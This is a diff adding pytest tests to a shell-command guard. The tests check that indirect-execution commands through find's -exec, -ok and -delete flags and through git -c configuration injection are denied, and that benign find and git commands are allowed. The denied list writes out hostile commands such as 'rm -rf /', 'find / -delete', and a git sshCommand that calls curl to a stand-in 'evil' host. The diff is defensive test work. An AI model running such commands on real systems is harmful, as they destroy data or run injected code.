@@ -470,3 +470,67 @@ def test_path_prefix_requires_full_path_match() -> None:
     bare = analyze("git push")
     # A path prefix demands the exact full path on the candidate side.
     assert not matches_command_prefix(bare.candidates[0], "/usr/bin/git")
+
+
+# ---------- indirectExecutionMessage (cross-SDK proposal M2, decision D2-A) ----------
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "find . -name '*.py' -exec rm -rf / {} +",
+        "find /tmp -execdir bash -c 'echo hi' ;",
+        "find . -ok rm {} ;",
+        "find . -okdir cat {} ;",
+        "gfind . -exec rm {} +",
+        "find / -delete",
+        "find . -name '*.tmp' -delete",
+        "git -c alias.x='!rm -rf /' x",
+        "git -calias.x='!echo hi' x",
+        "git -c core.pager='sh -c evil' log",
+        "git -c core.sshCommand='curl http://evil' fetch",
+        "git -c credential.helper='!steal' pull",
+        "git -c filter.evil.clean='sh -c evil' add .",
+        "git --config-env=alias.x=EVIL_ALIAS x",
+        "git -c Alias.X='!echo hi' x",
+        "git -c core.fsmonitor='hook.sh' status",
+        "git -c diff.external='difftool.sh' diff",
+    ],
+)
+def test_indirect_execution_payloads_are_denied(command: str) -> None:
+    assert_denied(command)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "find . -name '*.py'",
+        "find . -type f -newer marker",
+        "git -c color.ui=always status",
+        "git log",
+        "git -c user.name=ci commit -m msg",
+    ],
+)
+def test_benign_find_and_git_commands_are_allowed(command: str) -> None:
+    assert_allowed(command)
+
+
+def test_find_exec_deny_message_names_the_flag() -> None:
+    message = guard("find . -exec rm {} +")
+    assert message is not None and "-exec" in message
+    delete_message = guard("find / -delete")
+    assert delete_message is not None and "-delete" in delete_message
+
+
+def test_git_alias_body_is_rechecked_through_guards() -> None:
+    message = guard("git -c alias.x='!sudo ls' x")
+    assert message is not None and "git 配置注入高危命令" in message
+    assert "sudo" in message
+
+
+def test_git_alias_nested_dynamic_execution_is_denied() -> None:
+    assert_denied("git -c alias.x='!eval sudo ls' x")
+
+
+def test_indirect_execution_inside_eval_is_denied() -> None:
+    assert_denied("eval find / -delete")
